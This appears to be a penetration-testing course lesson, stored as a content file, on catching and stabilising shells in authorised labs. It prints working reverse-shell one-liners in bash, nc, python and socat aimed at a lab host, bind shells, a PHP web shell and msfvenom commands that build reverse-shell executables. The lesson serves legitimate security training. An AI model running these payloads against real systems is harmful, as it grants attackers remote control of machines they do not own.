@@ -1,0 +1,67 @@
+title = "Shells and payloads"
+summary = "Catch a shell on a machine you are allowed to test, make it usable, and know how each payload actually reaches you."
+topic = "Networks / Servers"
+next = ["px-first-reverse-shell", "px-what-the-shell", "px-msfvenom-payloads", "px-web-shells"]
+html = '''
+<p>Everything on this page is for machines you own or are explicitly allowed to test: your own virtual machines, intentionally vulnerable targets, and CTF or lab boxes. Running a payload against a system you do not have permission to touch is a crime, not practice.</p>
+<p>A "shell" is just a program that reads commands and runs them. When you exploit a service, the prize is almost always a shell on the other machine: a way to type commands as whoever that service runs as. This page is about the plumbing that gets a shell to your keyboard, not about the bug that starts it.</p>
+<h2>Bind shell or reverse shell: who listens?</h2>
+<p>There are only two shapes, and the whole difference is which side opens a listening port.</p>
+<ul><li><strong>Bind shell.</strong> The target opens a port and waits. You connect to it. Simple, but a target firewall almost always blocks new inbound ports, so this mostly works on the same LAN or against a machine with no firewall.</li><li><strong>Reverse shell.</strong> You open a port and wait. The target connects back out to you. This is what you use in practice, because outbound connections (to port 443, say) usually pass where inbound ones are blocked, and it works through NAT.</li></ul>
+<p>Learn both, reach for reverse.</p>
+<h2>Your listener</h2>
+<p>On the machine that will catch the shell, open a listener. The classic is netcat:</p>
+<pre>nc -lvnp 4444</pre>
+<p><code>-l</code> listen, <code>-v</code> verbose, <code>-n</code> no DNS, <code>-p 4444</code> the port. <code>ncat --ssl -lvnp 4444</code> adds TLS; <code>socat -d -d TCP-LISTEN:4444 STDOUT</code> is the heavier tool you will want for a real terminal (below).</p>
+<h2>Reverse shell payloads</h2>
+<p>These are the one-liners you run on the target once you have code execution. Point them at your listener's address and port.</p>
+<pre># bash, using bash's own /dev/tcp feature (no nc needed on the target)
+bash -i &gt;&amp; /dev/tcp/10.10.14.1/4444 0&gt;&amp;1
+
+# plain sh, when bash is not present
+sh -i &gt;&amp; /dev/tcp/10.10.14.1/4444 0&gt;&amp;1
+
+# named pipe + nc, when nc has no -e
+rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2&gt;&amp;1 | nc 10.10.14.1 4444 &gt; /tmp/f
+
+# python, nearly always installed
+python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.10.14.1",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call(["/bin/sh","-i"])'</pre>
+<p>A <strong>bind shell</strong> is the mirror image: the target listens, you connect.</p>
+<pre># on the target
+nc -lvnp 4444 -e /bin/bash        # or: mkfifo /tmp/f; cat /tmp/f|/bin/sh 2&gt;&amp;1|nc -lvnp 4444&gt;/tmp/f
+# on your machine
+nc 10.10.10.5 4444</pre>
+<p>Do not memorise these. Understand the four pieces every reverse shell has (a socket to your address, the three file descriptors 0/1/2 wired to that socket, a shell, interactive mode) and you can rebuild any of them. The site <a href="https://www.revshells.com/">revshells.com</a> and the <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md">PayloadsAllTheThings reverse-shell cheat sheet</a> list them for any language; the skill is reading one and saying what each part does.</p>
+<h2>Make the shell usable</h2>
+<p>A raw reverse shell is miserable: no tab completion, no arrow keys, Ctrl-C kills the whole shell instead of the running command. Upgrade it to a real terminal (a PTY):</p>
+<pre># on the target shell
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+# then background it: press Ctrl-Z
+# on your machine
+stty raw -echo; fg
+# press Enter, then on the target shell:
+export TERM=xterm
+stty rows 50 cols 200        # match your own terminal; find yours with `stty size`</pre>
+<p>The fuller way is <code>socat</code> on both ends, which gives a true PTY in one step:</p>
+<pre># your machine
+socat file:`tty`,raw,echo=0 TCP-LISTEN:4444
+# the target (socat must be present or uploaded)
+socat TCP:10.10.14.1:4444 EXEC:'bash -li',pty,stderr,setsid,sigint,sane</pre>
+<h2>Web shells</h2>
+<p>When the foothold is a web bug, the first shell is often a <strong>web shell</strong>: a small script you upload or inject that runs commands for you over HTTP.</p>
+<pre>&lt;?php system($_GET['c']); ?&gt;</pre>
+<p>Drop that as <code>s.php</code>, then browse to <code>s.php?c=id</code>. From there you run one of the reverse-shell one-liners above to trade the clumsy web shell for a proper connection back. Getting the file there, and past the checks that try to stop you, is web work: see <a ref="ps-file-upload">ps-file-upload</a> for upload-to-code-execution and <a ref="ps-os-command-injection">ps-os-command-injection</a> when a field is passed to a shell. Do not duplicate the web track here; these payloads are the bridge from a web bug to a shell on the box.</p>
+<h2>msfvenom: payloads as files and bytes</h2>
+<p><code>msfvenom</code> builds a payload as a standalone file when a one-liner will not do (a Windows <code>.exe</code>, an ELF, shellcode to paste into an exploit). Build one on your own VM and read what comes out:</p>
+<pre># a Linux reverse shell as an ELF
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f elf -o sh.elf
+# a Windows reverse shell as an exe
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f exe -o sh.exe
+# raw bytes to drop into an exploit, minus bad bytes
+msfvenom -p linux/x64/exec CMD=/bin/sh -b '\x00\x0a' -f c</pre>
+<p>Two ideas worth understanding, not just running:</p>
+<ul><li><strong>Staged vs stageless.</strong> <code>shell_reverse_tcp</code> (underscores) is stageless: the whole shell is in the payload. <code>shell/reverse_tcp</code> (slash) is staged: a tiny first stage connects back and downloads the rest. Staged payloads are smaller but need a matching handler (<code>exploit/multi/handler</code> with the same <code>PAYLOAD</code>).</li><li><strong>Encoders are not evasion.</strong> <code>-e x86/shikata_ga_nai -i 3</code> rewrites the bytes to avoid characters an exploit cannot carry (a NUL, a newline), and decodes itself at runtime. That was once used to dodge antivirus; today signatures match the decoder stub, so encoding is about bad characters, not hiding. To write payload bytes by hand and understand the constraints, see <a ref="#shellcode">#lesson-shellcode</a> and the Shellcode skill.</li></ul>
+<p>Catch an msfvenom payload with the same <code>nc</code> listener for a <code>shell_reverse_tcp</code>, or with Metasploit's <code>multi/handler</code> for a staged or meterpreter payload.</p>
+<h2>Where to practise</h2>
+<ul><li><a ref="px-first-reverse-shell">px-first-reverse-shell</a> has you build a listener and catch bash, sh and a bind shell on your own VM, then stabilise the TTY, so the plumbing is muscle memory.</li><li><a ref="px-what-the-shell">px-what-the-shell</a> (TryHackMe) walks every variant end to end on a box they give you.</li><li>Then turn a web bug into a shell with <a ref="ps-file-upload">ps-file-upload</a>, and carry the shell into <a ref="#linux-privesc">#lesson-linux-privesc</a> to go from that first user to root.</li></ul>
+'''
